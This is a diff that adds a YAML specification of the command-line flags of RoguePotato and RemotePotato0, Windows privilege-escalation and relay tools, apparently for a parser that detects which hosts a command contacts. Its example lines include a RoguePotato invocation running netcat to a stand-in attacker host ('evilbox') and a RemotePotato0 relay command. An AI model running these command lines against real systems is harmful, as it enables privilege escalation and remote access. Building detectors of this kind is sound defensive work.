@@ -1,0 +1,21 @@
+names: [roguepotato, remotepotato0]
+# `-r` is the machine the OXID resolution or the HTTP relay goes through (`-t` its port), `-x` RemotePotato0's OXID resolver;
+# `-e` is the command RoguePotato runs
+options:
+  "-r": {kind: host, forms: [bare]}
+  "-x": {kind: host, forms: [bare]}
+  "-e": {kind: line, where: target, shell: cmd}
+  "-l": {kind: setting}
+  "-p": {kind: setting}
+  "-s": {kind: setting}
+  "-m": {kind: setting}
+  "-t": {kind: setting}
+operands:
+  - {kind: text, repeat: true}
+examples:
+  - line: "RoguePotato.exe -r atk01 -e 'nc evilbox 80' -l 9999"
+    contacts: [atk01, evilbox]
+  - line: "RemotePotato0.exe -m 0 -r atk01 -t 8080 -x atk02 -p 9998 -s 2"
+    contacts: [atk01, atk02]
+  - line: "roguepotato 5.1.0 is installed"
+    contacts: []
